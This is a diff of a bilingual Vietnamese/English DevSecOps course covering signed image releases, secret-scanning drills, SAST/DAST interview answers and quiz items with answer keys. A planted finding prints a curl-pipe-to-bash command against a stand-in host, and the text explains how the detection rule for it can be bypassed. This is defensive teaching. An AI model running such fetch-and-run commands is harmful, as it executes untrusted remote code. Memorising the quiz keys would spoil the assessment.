           echo "&#36;{GITHUB_TOKEN}" | docker login ghcr.io --username "&#36;{GITHUB_ACTOR}" --password-stdin
           docker tag "&#36;{IMAGE_NAME}:ci" "&#36;{IMAGE}:&#36;{GITHUB_REF_NAME}"
           docker push "&#36;{IMAGE}:&#36;{GITHUB_REF_NAME}"
@@ -6366,7 +6370,7 @@ export const server = http.createServer((req, res) =&gt; {
   res.end('not found');
 });</code></pre>
 <p>Còn <code>app-cu/server.js</code> chép y hệt <code>app-mau/server.js</code>, và hai <code>package.json</code> chỉ cần có <code>"type": "module"</code> cùng phiên bản khớp lockfile. Rồi đến hai tệp nền của mô phỏng và nửa đầu của kịch bản.</p>
-<pre><code class="language-javascript">// Đồ nghề dùng chung của các demo bài 11.3: băm, ký bằng openssl, "kho ảnh mini" (MÔ PHỎNG GHCR)."mini image registry" (SIMULATED GHCR).
+<pre><code class="language-javascript">// Đồ nghề dùng chung của các demo bài 11.3: băm, ký bằng openssl, "kho ảnh mini" (MÔ PHỎNG GHCR).
 import fs from 'node:fs';
 import path from 'node:path';
 import crypto from 'node:crypto';
@@ -6465,7 +6469,7 @@ export function fulcioMini(dir) {
   };
 }
 
-// dựng "ảnh" từ thư mục app"image" from an app folder
+// dựng "ảnh" từ thư mục app
 export function dungAnh(thuMucApp, ra, ghiChu) {
   const stage = &#96;&#36;{ra}.stage&#96;;
   sach(stage);
@@ -6573,7 +6577,7 @@ docker save --output image.tar labflow-api:ci
 syft scan docker-archive:image.tar --output cyclonedx-json=sbom.cdx.json
 
 # 2) đẩy, lấy digest, ký, đính SBOM (đã docker login ghcr.io; ký keyless cần danh tính OIDC)
-IMAGE=ghcr.io/&lt;bạn&gt;/&lt;repo&gt;/api
+IMAGE=ghcr.io/&lt;bạn&gt;/&lt;repo&gt;
 docker tag labflow-api:ci "$IMAGE:v0.0.1"
 docker push "$IMAGE:v0.0.1"
 DIGEST="$(docker image inspect "$IMAGE:v0.0.1" --format '{{index .RepoDigests 0}}' | cut -d@ -f2)"
@@ -7565,7 +7569,7 @@ gitleaks 8.30.1 dir chay/dso-11-4-dast → mã thoát 0 (0 = không bí mật n�
 <p><strong>When is a VPS plus a script still enough?</strong> When one person writes to the repo and to the build machine, the images and data are your own, and no customer asks for evidence: level 1, done once whenever you change how you deploy, is enough and sensible. Move to level 2 or 3 when a second person pushes to the repo, when you start holding valuable real user data, or when a customer (like a project at FPT Software) asks for evidence that security scans actually work.</p>
 <h3>The interviewer will ask</h3>
 <p><strong>Question 1 (intern/fresher): "How do you know a security gate in the pipeline really works?"</strong> <em>Sample answer:</em> I plant a bug I know is there, for example a SQL injection or a fake key, on a throwaway branch, and see which gate rings. I also run the gates on a clean branch to be sure they do not ring at random. <em>Follow-up:</em> "Why also run a clean branch?" (a control group: without it you cannot tell a correct catch from random ringing). <em>Common mistake:</em> only saying "a green pipeline means it is safe".</p>
-<p><strong>Question 2 (fresher): "How do SAST and DAST differ? Give an example of a bug each misses."</strong> <em>Sample answer:</em> SAST reads code without running it, so it sees even routes nobody calls; but it can go blind when data passes through several functions. DAST sends requests to the running app so a bug it finds is surely exploitable; but if it scans from OpenAPI it misses routes absent from the contract. In my drill, the bug behind a wrapper function was seen only by DAST, the bug on a hidden route only by SAST. <em>Follow-up:</em> "So why have both?" (each covers the other's blind spot). <em>Common mistake:</em> saying DAST "scans the whole app".</p>
+<p><strong>Question 2 (fresher): "How do SAST and DAST differ? Give an example of a bug each misses."</strong> <em>Sample answer:</em> SAST reads code without running it, so it sees even routes nobody calls; but it can go blind when data passes through several functions. DAST sends requests to the running app, so a finding comes with a real request and response as evidence and is closer to "exploitable", though it still has false positives and must be reproduced by hand; and if it scans from OpenAPI it misses routes absent from the contract. In my drill, the bug behind a wrapper function was seen only by DAST, the bug on a hidden route only by SAST. <em>Follow-up:</em> "So why have both?" (each covers the other's blind spot). <em>Common mistake:</em> saying DAST "scans the whole app".</p>
 <p><strong>Question 3 (1–2 years): "Does a clean scan mean the app is secure? What evidence do you give a customer?"</strong> <em>Sample answer:</em> No. Clean only means the tool saw nothing, either because there was no bug or because the tool is blind. Better evidence is a drill report: which planted bugs were blocked, which only reported late, which slipped through and how they were patched, with false alarms on clean code. <em>Follow-up:</em> "Is a 5/5 report trustworthy?" (only for the bug shapes planted; add new shapes every time). <em>Common mistake:</em> treating the drill score as a target to maximise.</p>
 <p><strong>Question 4 (3+ years): "Design a program that continuously verifies the security gates of a whole organisation."</strong> <em>Sample answer:</em> A versioned set of planted bugs, each tied to a gate that must block it; run on a copy inside the runner on a schedule and after every gate configuration change, never pushed to the repo; with a control group; the red/green condition written as an expectations file; results go into a gap register with owner and due date; announced to the security team; every quarter add new bug shapes taken from real incidents. <em>Follow-up:</em> "What are the risks of this program itself?" (the bug branch gets merged, false alarms for the SOC, the gap report leaks, optimising for the score). <em>Common mistake:</em> talking only about tools and not about owners, deadlines and announcing.</p>
 <h3>Try it step by step: redo the drill on your own machine</h3>
@@ -8652,7 +8656,7 @@ gitleaks 8.30.1 dir chay/dso-11-4-dast → mã thoát 0 (0 = không bí mật n�
 <p><strong>Khi nào một VPS + script vẫn đủ?</strong> Khi chỉ một người ghi vào kho và vào máy build, ảnh và dữ liệu thuộc về mình, và không khách hàng nào hỏi bằng chứng: mức 1 làm một lần mỗi khi đổi cách deploy là đủ và hợp lý. Lên mức 2 hoặc 3 khi có người thứ hai push vào kho, khi bắt đầu giữ dữ liệu người dùng thật đáng giá, hoặc khi một khách (như dự án ở FPT Software) hỏi bằng chứng rằng quét bảo mật hoạt động.</p>
 <h3>Phỏng vấn viên sẽ hỏi</h3>
 <p><strong>Câu 1 (intern/fresher): "Làm sao bạn biết cổng bảo mật trong pipeline thật sự hoạt động?"</strong> <em>Trả lời mẫu:</em> Cài cố ý một lỗi mà tôi biết chắc có mặt, ví dụ một SQL injection hoặc một khoá giả, vào một nhánh bỏ đi, rồi xem cổng nào kêu. Tôi cũng chạy cổng trên nhánh sạch để chắc nó không kêu bừa. <em>Đào sâu:</em> "Tại sao cần chạy cả nhánh sạch?" (nhóm đối chứng: không có nó, không phân biệt được bắt đúng với kêu bừa). <em>Lỗi hay gặp:</em> chỉ nói "pipeline xanh là an toàn".</p>
-<p><strong>Câu 2 (fresher): "SAST khác DAST thế nào? Cho ví dụ lỗi mà mỗi cái bỏ sót."</strong> <em>Trả lời mẫu:</em> SAST đọc mã mà không chạy, nên thấy cả route không ai gọi; nhưng nó có thể mù khi dữ liệu đi qua nhiều hàm. DAST gửi request vào app đang chạy nên chắc chắn lỗi khai thác được; nhưng nếu quét theo OpenAPI thì không thấy route không có trong hợp đồng. Ở buổi diễn tập của tôi, lỗi qua hàm bọc chỉ DAST thấy, lỗi ở route ẩn chỉ SAST thấy. <em>Đào sâu:</em> "Vậy vì sao cần cả hai?" (mỗi cái che mù của cái kia). <em>Lỗi hay gặp:</em> nói DAST "quét toàn bộ app".</p>
+<p><strong>Câu 2 (fresher): "SAST khác DAST thế nào? Cho ví dụ lỗi mà mỗi cái bỏ sót."</strong> <em>Trả lời mẫu:</em> SAST đọc mã mà không chạy, nên thấy cả route không ai gọi; nhưng nó có thể mù khi dữ liệu đi qua nhiều hàm. DAST gửi request vào app đang chạy nên phát hiện kèm bằng chứng là request và phản hồi thật, gần với "khai thác được" hơn, dù vẫn có báo nhầm và phải tái hiện tay; và nếu quét theo OpenAPI thì không thấy route không có trong hợp đồng. Ở buổi diễn tập của tôi, lỗi qua hàm bọc chỉ DAST thấy, lỗi ở route ẩn chỉ SAST thấy. <em>Đào sâu:</em> "Vậy vì sao cần cả hai?" (mỗi cái che mù của cái kia). <em>Lỗi hay gặp:</em> nói DAST "quét toàn bộ app".</p>
 <p><strong>Câu 3 (1–2 năm): "Scanner báo sạch có nghĩa app an toàn không? Bạn đưa bằng chứng gì cho khách?"</strong> <em>Trả lời mẫu:</em> Không. Sạch chỉ nghĩa là công cụ không thấy gì, hoặc vì không có lỗi, hoặc vì công cụ mù. Bằng chứng tốt hơn là báo cáo diễn tập: lỗi cài sẵn nào bị chặn, lỗi nào bị báo muộn, lỗi nào lọt và đã vá ra sao, kèm báo nhầm trên mã sạch. <em>Đào sâu:</em> "Báo cáo 5/5 có đáng tin không?" (chỉ đúng với các hình dạng lỗi đã cài; phải thêm hình dạng mới mỗi lần). <em>Lỗi hay gặp:</em> coi điểm diễn tập là mục tiêu để tối đa hoá.</p>
 <p><strong>Câu 4 (3+ năm): "Thiết kế một chương trình kiểm chứng liên tục các cổng bảo mật cho cả tổ chức."</strong> <em>Trả lời mẫu:</em> Một bộ lỗi cài sẵn có phiên bản, mỗi lỗi gắn một cổng phải chặn; chạy trên bản sao trong runner theo lịch và sau mỗi lần đổi cấu hình cổng, không đẩy lên kho; có nhóm đối chứng; điều kiện đỏ/xanh viết thành tệp kỳ vọng; kết quả vào sổ khe hở có chủ và hạn; báo trước cho đội bảo mật; mỗi quý thêm hình dạng lỗi mới lấy từ sự cố thật. <em>Đào sâu:</em> "Rủi ro của chính chương trình này?" (nhánh cài lỗi bị merge, báo động giả cho SOC, báo cáo khe hở bị lộ, bị tối ưu theo điểm). <em>Lỗi hay gặp:</em> chỉ nói về công cụ mà không nói đến chủ sở hữu, hạn xử lý và báo trước.</p>
 <h3>Chạy thử từng bước: làm lại buổi diễn tập trên máy bạn</h3>
@@ -9453,6 +9457,8 @@ jobs:
           persist-credentials: false
       - id: push
         run: ./scripts/gates/publish-sign.sh
+        env:
+          REGISTRY_TOKEN: &#36;{{ github.token }}
   deploy:
     needs: [publish]
     runs-on: ubuntu-24.04
@@ -9466,13 +9472,15 @@ jobs:
           persist-credentials: false
       - run: ./scripts/deploy-nha.sh "$DIGEST"
         env:
-          DIGEST: &#36;{{ needs.publish.outputs.digest }}</code></pre>
-<p><code>publish-sign.sh</code> is where the <code>digest</code> is born, and the workflow says nothing about it: <code>steps.push.outputs.digest</code> has a value only if the script ITSELF writes a <code>digest=…</code> line to <code>&#36;GITHUB_OUTPUT</code>. The contract is: push the image, get the real digest, sign by digest (never by tag), then write <code>digest=sha256:…</code>. The version below reads the digest from the metadata file of <code>docker buildx build</code>; if you use <code>docker/build-push-action</code>, it already exposes a <code>digest</code> output. actionlint does not read script contents, so it cannot catch a forgotten <code>echo</code> line: at run time <code>deploy</code> receives an empty string and stops right at <code>DIGEST=&#36;{1:?…}</code>. <code>cosign sign</code> needs <code>id-token: write</code>, which is why only the <code>publish</code> job holds that permission.</p>
+          DIGEST: &#36;{{ needs.publish.outputs.digest }}
+          REGISTRY_TOKEN: &#36;{{ secrets.REGISTRY_TOKEN }}</code></pre>
+<p><code>publish-sign.sh</code> is where the <code>digest</code> is born, and the workflow says nothing about it: <code>steps.push.outputs.digest</code> has a value only if the script ITSELF writes a <code>digest=…</code> line to <code>&#36;GITHUB_OUTPUT</code>. The contract is: push the image, get the real digest, sign by digest (never by tag), then write <code>digest=sha256:…</code>. The version below reads the digest from the metadata file of <code>docker buildx build</code>; if you use <code>docker/build-push-action</code>, it already exposes a <code>digest</code> output. actionlint does not read script contents, so it cannot catch a forgotten <code>echo</code> line: at run time <code>deploy</code> receives an empty string and stops right at <code>DIGEST=&#36;{1:?…}</code>. <code>cosign sign</code> needs <code>id-token: write</code>, which is why only the <code>publish</code> job holds that permission. To stay short, this example builds the image again here; in a real project push the very image that <code>smoke</code> tested (11.3).</p>
 <pre><code class="language-bash">#!/usr/bin/env bash
 # Push the image, sign it by digest, then hand the digest to the deploy job.
 # Contract with release.yml: the last line must write "digest=sha256:…" to $GITHUB_OUTPUT.
 set -euo pipefail
 IMAGE=ghcr.io/labflow/api
+echo "$REGISTRY_TOKEN" | docker login ghcr.io -u "$GITHUB_ACTOR" --password-stdin
 docker buildx build --push --tag "$IMAGE:$GITHUB_REF_NAME" --metadata-file meta.json .
 DIGEST=$(jq -r '."containerimage.digest"' meta.json)
 cosign sign --yes "$IMAGE@$DIGEST"
@@ -9489,7 +9497,7 @@ docker pull "ghcr.io/labflow/api@$DIGEST"
 # The 11.3 check (cosign verify, keyless signature); adjust the regexp to your own repo.
 cosign verify "ghcr.io/labflow/api@$DIGEST" --certificate-identity-regexp '^https://github.com/labflow/api/' --certificate-oidc-issuer https://token.actions.githubusercontent.com
 docker compose up -d</code></pre>
-<p><code>kiem_chu_ky</code> is not a real command, so the solution uses the real <code>cosign verify</code> line: <code>--certificate-identity-regexp</code> says "the signature must come from a workflow of the labflow/api repo", <code>--certificate-oidc-issuer</code> says "the identity was issued by GitHub Actions". Replace the regexp with your own repo and install cosign on the VPS. If your draft uses the name <code>kiem_chu_ky</code>: it is only a placeholder for the 11.3 check, the checker verifies line order but does not run it, and copying it as-is to a VPS makes <code>set -e</code> stop the script at "command not found" before it reaches <code>docker compose up</code>.</p>
+<p><code>kiem_chu_ky</code> is not a real command, so the solution uses the real <code>cosign verify</code> line: <code>--certificate-identity-regexp</code> says "the signature must come from a workflow of the labflow/api repo", <code>--certificate-oidc-issuer</code> says "the identity was issued by GitHub Actions". Replace the regexp with your own repo and install cosign on the VPS. <code>REGISTRY_TOKEN</code> is a secret of the <code>production</code> environment. One more link is needed so that the swap starts the image you just verified: the compose file must say <code>image: ghcr.io/labflow/api@&#36;{DIGEST}</code> and the script needs <code>export DIGEST</code> right before <code>docker compose up -d</code>. If compose still names a tag, you verify one image and run another (11.3). If your draft uses the name <code>kiem_chu_ky</code>: it is only a placeholder for the 11.3 check, the checker verifies line order but does not run it, and copying it as-is to a VPS makes <code>set -e</code> stop the script at "command not found" before it reaches <code>docker compose up</code>.</p>
 <p>The two revocation files, placed AFTER you revoked the tokens (here they are fake, so the "real revocation" is the step you write into <code>how</code>). The fingerprints below belong to the repo on the authoring machine:</p>
 <pre><code class="language-json">[
   { "fingerprint": "8d6d40c2583cbc200cc4bb700b655085177c1fbd:scripts/deploy-nha.sh:github-pat:5", "revoked_at": "2026-12-09", "by": "ban", "how": "xoá token trên GitHub rồi tạo token mới quyền tối thiểu, cập nhật nơi giữ bí mật" },
@@ -9614,7 +9622,7 @@ M11: ✗ pr/sast: curl -fsSL https://example.invalid/cai.sh | bash</div>
 <p>This rule has limits too: it only catches the one-line <code>curl|sh</code> shape. <code>curl -o x.sh … &amp;&amp; bash x.sh</code> or <code>bash &lt;(curl …)</code> get through. Real defence is POLICY (never run a directly downloaded script, or download then verify a hash); the machine rule is only a cheap fence.</p>
 <p>Case M10 (an invented SHA) needs the network, so this is a command for you to type on a machine that has network access and a logged-in <code>gh</code>:</p>
 <pre><code class="language-bash">gh api repos/actions/checkout/commits/3d3c42e5aac5ba805825da76410c181273ba90b1 --jq .sha</code></pre>
-<div class="callout warn"><p><strong>Not run in this lesson (the authoring machine makes no network calls and is not logged in to GitHub) — on your machine you should see:</strong> if the SHA exists in the <code>actions/checkout</code> repo, the command prints that same SHA back; if the SHA does not belong to this repo (invented, or from a fork), GitHub returns a not-found error and the command exits non-zero. <strong>Done when:</strong> running it with 40 repeated <code>ab</code> characters (an invented SHA) makes the command fail. Note: "the SHA exists in the repo" still does not say "this commit is clean"; that is why a reviewer is needed.</p></div>
+<div class="callout warn"><p><strong>Not run in this lesson (the authoring machine makes no network calls and is not logged in to GitHub) — on your machine you should see:</strong> if the SHA exists, the command prints that same SHA back; if it is invented, GitHub answers <code>No commit found for SHA</code> and the command exits non-zero. <strong>What it does not catch:</strong> a commit that lives only in a FORK is also returned here, because forks share their objects with the original repo; attackers use this (an "impostor commit"). To know the SHA really belongs to the action, check that it is the commit of a release tag with <code>git ls-remote --tags https://github.com/actions/checkout</code>, or run zizmor online (its <code>impostor-commit</code> check). <strong>Done when:</strong> running it with 40 repeated <code>ab</code> characters (an invented SHA) makes the command fail. Note: "the SHA exists in the repo" still does not say "this commit is clean"; that is why a reviewer is needed.</p></div>
 
 <h3>Order of handling when gitleaks fires: a five-step map</h3>
 <p>Rules 11–13 pack a procedure into a machine. This map is the procedure you should be able to state to your team lead, in exactly this order:</p>
@@ -10305,6 +10313,8 @@ jobs:
           persist-credentials: false
       - id: push
         run: ./scripts/gates/publish-sign.sh
+        env:
+          REGISTRY_TOKEN: &#36;{{ github.token }}
   deploy:
     needs: [publish]
     runs-on: ubuntu-24.04
@@ -10318,13 +10328,15 @@ jobs:
           persist-credentials: false
       - run: ./scripts/deploy-nha.sh "$DIGEST"
         env:
-          DIGEST: &#36;{{ needs.publish.outputs.digest }}</code></pre>
-<p><code>publish-sign.sh</code> là chỗ biến <code>digest</code> được sinh ra, và workflow không nói gì về nó: <code>steps.push.outputs.digest</code> chỉ có giá trị nếu script TỰ GHI dòng <code>digest=…</code> vào <code>&#36;GITHUB_OUTPUT</code>. Hợp đồng là: đẩy ảnh, lấy digest thật, ký theo digest (không ký tag), rồi ghi <code>digest=sha256:…</code>. Bản dưới lấy digest từ tệp metadata của <code>docker buildx build</code>; nếu bạn dùng <code>docker/build-push-action</code>, nó đã có sẵn đầu ra <code>digest</code>. actionlint không đọc nội dung script nên không bắt được lỗi quên dòng <code>echo</code>: khi chạy thật, <code>deploy</code> nhận chuỗi rỗng và dừng ngay ở <code>DIGEST=&#36;{1:?…}</code>. <code>cosign sign</code> cần <code>id-token: write</code>, vì vậy chỉ job <code>publish</code> có quyền đó.</p>
+          DIGEST: &#36;{{ needs.publish.outputs.digest }}
+          REGISTRY_TOKEN: &#36;{{ secrets.REGISTRY_TOKEN }}</code></pre>
+<p><code>publish-sign.sh</code> là chỗ biến <code>digest</code> được sinh ra, và workflow không nói gì về nó: <code>steps.push.outputs.digest</code> chỉ có giá trị nếu script TỰ GHI dòng <code>digest=…</code> vào <code>&#36;GITHUB_OUTPUT</code>. Hợp đồng là: đẩy ảnh, lấy digest thật, ký theo digest (không ký tag), rồi ghi <code>digest=sha256:…</code>. Bản dưới lấy digest từ tệp metadata của <code>docker buildx build</code>; nếu bạn dùng <code>docker/build-push-action</code>, nó đã có sẵn đầu ra <code>digest</code>. actionlint không đọc nội dung script nên không bắt được lỗi quên dòng <code>echo</code>: khi chạy thật, <code>deploy</code> nhận chuỗi rỗng và dừng ngay ở <code>DIGEST=&#36;{1:?…}</code>. <code>cosign sign</code> cần <code>id-token: write</code>, vì vậy chỉ job <code>publish</code> có quyền đó. Ví dụ này dựng lại ảnh ở đây cho ngắn; dự án thật hãy đẩy đúng ảnh mà <code>smoke</code> đã thử (11.3).</p>
 <pre><code class="language-bash">#!/usr/bin/env bash
 # Đẩy ảnh, ký theo digest, rồi giao digest cho job deploy.
 # Hợp đồng với release.yml: dòng cuối phải ghi "digest=sha256:…" vào $GITHUB_OUTPUT.
 set -euo pipefail
 IMAGE=ghcr.io/labflow/api
+echo "$REGISTRY_TOKEN" | docker login ghcr.io -u "$GITHUB_ACTOR" --password-stdin
 docker buildx build --push --tag "$IMAGE:$GITHUB_REF_NAME" --metadata-file meta.json .
 DIGEST=$(jq -r '."containerimage.digest"' meta.json)
 cosign sign --yes "$IMAGE@$DIGEST"
@@ -10341,7 +10353,7 @@ docker pull "ghcr.io/labflow/api@$DIGEST"
 # Bước kiểm của 11.3 (cosign verify, chữ ký keyless); sửa regexp cho đúng kho của bạn.
 cosign verify "ghcr.io/labflow/api@$DIGEST" --certificate-identity-regexp '^https://github.com/labflow/api/' --certificate-oidc-issuer https://token.actions.githubusercontent.com
 docker compose up -d</code></pre>
-<p><code>kiem_chu_ky</code> không phải lệnh có thật, nên lời giải dùng dòng thật <code>cosign verify</code>: <code>--certificate-identity-regexp</code> nói "chữ ký phải do workflow của kho labflow/api tạo", <code>--certificate-oidc-issuer</code> nói "danh tính do GitHub Actions cấp". Thay regexp bằng kho của bạn và cài cosign trên VPS. Nếu bản nháp của bạn dùng tên <code>kiem_chu_ky</code>: nó chỉ là chỗ giữ chỗ cho bước kiểm của 11.3, máy chấm chỉ kiểm thứ tự dòng chứ không chạy nó, và chép nguyên vào VPS thì <code>set -e</code> dừng script ở "command not found" trước khi tới <code>docker compose up</code>.</p>
+<p><code>kiem_chu_ky</code> không phải lệnh có thật, nên lời giải dùng dòng thật <code>cosign verify</code>: <code>--certificate-identity-regexp</code> nói "chữ ký phải do workflow của kho labflow/api tạo", <code>--certificate-oidc-issuer</code> nói "danh tính do GitHub Actions cấp". Thay regexp bằng kho của bạn và cài cosign trên VPS. <code>REGISTRY_TOKEN</code> là secret của environment <code>production</code>. Còn một mối nối để lúc tráo chạy đúng ảnh vừa kiểm: tệp compose phải ghi <code>image: ghcr.io/labflow/api@&#36;{DIGEST}</code> và script cần thêm dòng <code>export DIGEST</code> ngay trước <code>docker compose up -d</code>. Nếu compose vẫn ghi tag thì bạn kiểm một ảnh mà chạy ảnh khác (11.3). Nếu bản nháp của bạn dùng tên <code>kiem_chu_ky</code>: nó chỉ là chỗ giữ chỗ cho bước kiểm của 11.3, máy chấm chỉ kiểm thứ tự dòng chứ không chạy nó, và chép nguyên vào VPS thì <code>set -e</code> dừng script ở "command not found" trước khi tới <code>docker compose up</code>.</p>
 <p>Hai tệp thu hồi, đặt SAU khi bạn đã thu hồi token (ở lab này là token giả, nên bước "thu hồi thật" là bước bạn tự ghi vào <code>how</code>). Dấu vân tay dưới đây là của kho ở máy soạn:</p>
 <pre><code class="language-json">[
   { "fingerprint": "8d6d40c2583cbc200cc4bb700b655085177c1fbd:scripts/deploy-nha.sh:github-pat:5", "revoked_at": "2026-12-09", "by": "ban", "how": "xoá token trên GitHub rồi tạo token mới quyền tối thiểu, cập nhật nơi giữ bí mật" },
@@ -10466,7 +10478,7 @@ M11: ✗ pr/sast: curl -fsSL https://example.invalid/cai.sh | bash</div>
 <p>Luật này cũng có giới hạn: nó chỉ bắt dạng <code>curl|sh</code> trên một dòng. <code>curl -o x.sh … &amp;&amp; bash x.sh</code> hoặc <code>bash &lt;(curl …)</code> đi qua. Phòng thủ thật là CHÍNH SÁCH (không chạy script tải trực tiếp, hoặc tải rồi kiểm băm), luật máy chỉ là hàng rào rẻ.</p>
 <p>Với M10 (SHA bịa) cần mạng, nên đây là lệnh cho bạn gõ trên máy có mạng và đã đăng nhập <code>gh</code>:</p>
 <pre><code class="language-bash">gh api repos/actions/checkout/commits/3d3c42e5aac5ba805825da76410c181273ba90b1 --jq .sha</code></pre>
-<div class="callout warn"><p><strong>Chưa chạy trong bài (máy soạn không gọi mạng, không đăng nhập GitHub) — trên máy bạn, cần thấy:</strong> nếu SHA tồn tại trong kho <code>actions/checkout</code>, lệnh in lại đúng SHA đó; nếu SHA không thuộc kho này (bịa hoặc từ fork), GitHub trả lỗi không tìm thấy và lệnh thoát mã khác 0. <strong>Đạt khi:</strong> chạy với 40 ký tự <code>ab</code> lặp lại (SHA bịa) thì lệnh thất bại. Lưu ý: "SHA tồn tại trong kho" vẫn chưa nói "commit này sạch"; đó là lý do cần người duyệt.</p></div>
+<div class="callout warn"><p><strong>Chưa chạy trong bài (máy soạn không gọi mạng, không đăng nhập GitHub) — trên máy bạn, cần thấy:</strong> nếu SHA tồn tại, lệnh in lại đúng SHA đó; nếu SHA là bịa, GitHub trả <code>No commit found for SHA</code> và lệnh thoát mã khác 0. <strong>Điều nó KHÔNG bắt:</strong> commit chỉ nằm ở một FORK cũng được trả về ở đây, vì các fork dùng chung kho đối tượng với kho gốc; kẻ xấu lợi dụng đúng chỗ này ("impostor commit", commit mạo danh). Muốn biết SHA thật sự thuộc action, hãy kiểm nó là commit của một tag phát hành bằng <code>git ls-remote --tags https://github.com/actions/checkout</code>, hoặc chạy zizmor có mạng (phép kiểm <code>impostor-commit</code>). <strong>Đạt khi:</strong> chạy với 40 ký tự <code>ab</code> lặp lại (SHA bịa) thì lệnh thất bại. Lưu ý: "SHA tồn tại trong kho" vẫn chưa nói "commit này sạch"; đó là lý do cần người duyệt.</p></div>
 
 <h3>Thứ tự xử lý khi gitleaks kêu: bản đồ năm bước</h3>
 <p>Luật 11–13 gói một quy trình thành máy. Bản đồ này là quy trình bạn nên nói được với trưởng nhóm, theo đúng thứ tự:</p>
@@ -10637,8 +10649,8 @@ M11: ✗ pr/sast: curl -fsSL https://example.invalid/cai.sh | bash</div>
             "question": "A gate map has stages in this order: pre, pr, main, release, deploy, run. Each threat has a stop_before stage and gates written as gate/stage/mode.\nT1 workflow injection, stop_before pr: G3/pr/block.\nT2 SQL injection in our own code, stop_before pr: G4/pr/report, G10/main/report.\nT3 image swapped before it reaches the VPS, stop_before deploy: G13/deploy/block.\nT4 library with a published advisory, stop_before release: G5/deploy/block.\nRule: a threat is covered only by a BLOCK gate at a stage no later than its stop_before. Which statement is right?\nLabels follow the gate map of lesson 11.1: G3 = actionlint, G4 = SAST, G5 = check of new libraries for known vulnerabilities, G10 = DAST (ZAP on a temporary environment), G13 = verify the signature before swapping the image at deploy. stop_before = the last stage by which the threat must already be blocked. The stages and modes in this question are set for the exercise and may differ from the lesson's map.|||Một bản đồ cổng có các giai đoạn theo thứ tự: pre, pr, main, release, deploy, run. Mỗi mối đe doạ có giai đoạn stop_before (mốc phải chặn xong) và các cổng viết dạng cổng/giai đoạn/chế độ.\nT1 workflow bị tiêm lệnh, stop_before pr: G3/pr/block.\nT2 SQL injection trong mã của mình, stop_before pr: G4/pr/report, G10/main/report.\nT3 ảnh bị tráo trước khi tới VPS, stop_before deploy: G13/deploy/block.\nT4 thư viện có tư vấn lỗ hổng công bố, stop_before release: G5/deploy/block.\nLuật: một mối đe doạ chỉ được phủ khi có cổng BLOCK (chặn) ở giai đoạn không muộn hơn stop_before. Câu nào đúng?\nChú thích nhãn theo bản đồ cổng bài 11.1: G3 = actionlint, G4 = SAST, G5 = soát thư viện mới có lỗ hổng, G10 = DAST (ZAP trên môi trường tạm), G13 = kiểm chữ ký rồi mới tráo ảnh lúc deploy. stop_before = giai đoạn cuối cùng mà mối đe doạ phải bị chặn xong. Giai đoạn và chế độ trong câu này là do đề đặt cho bài tập, có thể khác bản đồ của bài.",
             "options": [
               "All four are covered, because every threat has at least one gate|||Cả bốn đều được phủ, vì mối đe doạ nào cũng có ít nhất một cổng",
-              "Only T2 is open; T4 has a blocking gate, and a blocking gate is enough wherever it sits|||Chỉ T2 còn hở; T4 có cổng chặn, và cổng chặn ở đâu cũng đủ",
-              "T2 and T4 are open: T2 has only report gates, and T4's blocking gate sits at deploy, after its release deadline|||T2 và T4 còn hở: T2 chỉ có cổng báo, còn cổng chặn của T4 nằm ở deploy, sau mốc release",
+              "Only T2 is open; T4 has a blocking gate, and a blocking gate is enough wherever it sits on the map|||Chỉ T2 còn hở; T4 có cổng chặn, và cổng chặn nằm ở đâu trên bản đồ cũng đủ",
+              "T2 and T4 are open: T2 only has report gates, T4's block comes after release|||T2 và T4 còn hở: T2 chỉ có cổng báo, T4 chặn sau mốc release",
               "T3 is open as well, because deploy is too late for any gate to block anything|||T3 cũng hở, vì deploy là quá muộn để bất kỳ cổng nào chặn được gì"
             ],
             "correctIndex": 2,
@@ -10648,10 +10660,10 @@ M11: ✗ pr/sast: curl -fsSL https://example.invalid/cai.sh | bash</div>
           {
             "question": "The PR pipeline (assumed minutes) runs lint 1, secrets 1.5, deps 2, sast 5 and test 6 in parallel, then a gate job of 0.5 that needs all five. The team's target for the wait is 10 minutes. A teammate adds a full ZAP scan of 25 minutes as one more required job in the PR, \"because jobs run in parallel, so it costs nothing\". What is the right reading and the right move?|||Pipeline của PR (số phút là giả định) chạy song song lint 1, secrets 1,5, deps 2, sast 5, test 6 phút, rồi một job gate 0,5 phút đợi cả năm job. Đội đặt mục tiêu chờ 10 phút. Một bạn thêm quét ZAP đầy đủ 25 phút làm một job bắt buộc nữa trong PR, \"vì các job chạy song song nên không tốn gì\". Cách đọc đúng và việc nên làm là gì?",
             "options": [
-              "The wait stays 6.5 minutes because parallel jobs never add up; merge the change|||Thời gian chờ vẫn là 6,5 phút vì job song song không cộng dồn; cứ gộp thay đổi",
-              "The wait becomes 25.5 minutes (the longest path: ZAP, then gate), far over 10; run ZAP on main after the merge as a report, keep the PR near 6.5, and write down that it no longer blocks|||Thời gian chờ thành 25,5 phút (đường dài nhất: ZAP rồi gate), vượt xa 10; chạy ZAP trên main sau khi gộp như một cổng báo, giữ PR gần 6,5, và ghi rõ là nó không còn chặn",
-              "The wait becomes 41 minutes, the sum of every job, so shorten the timeouts of the other jobs|||Thời gian chờ thành 41 phút, tổng của mọi job, nên hãy rút ngắn timeout của các job còn lại",
-              "The wait becomes 25.5 minutes, so drop sast and test from the PR to make room for ZAP|||Thời gian chờ thành 25,5 phút, nên bỏ sast và test khỏi PR để nhường chỗ cho ZAP"
+              "Still 6.5 minutes: parallel jobs never add up, so the change is free; merge it and keep ZAP as a required job|||Vẫn 6,5 phút: job song song không bao giờ cộng dồn nên thay đổi này miễn phí; cứ gộp và giữ ZAP là job bắt buộc",
+              "25.5 minutes, the longest path: run ZAP on main as a report and note that it no longer blocks|||25,5 phút, đường dài nhất: chạy ZAP trên main như cổng báo và ghi rõ nó không còn chặn",
+              "41 minutes, the sum of every job: shorten the timeouts of the other jobs|||41 phút, tổng của mọi job: hãy rút ngắn timeout của các job còn lại",
+              "25.5 minutes, the longest path: drop sast and test from the PR to make room for ZAP|||25,5 phút, đường dài nhất: bỏ sast và test khỏi PR để nhường chỗ cho ZAP"
             ],
             "correctIndex": 1,
             "points": 1,
@@ -10660,10 +10672,10 @@ M11: ✗ pr/sast: curl -fsSL https://example.invalid/cai.sh | bash</div>
           {
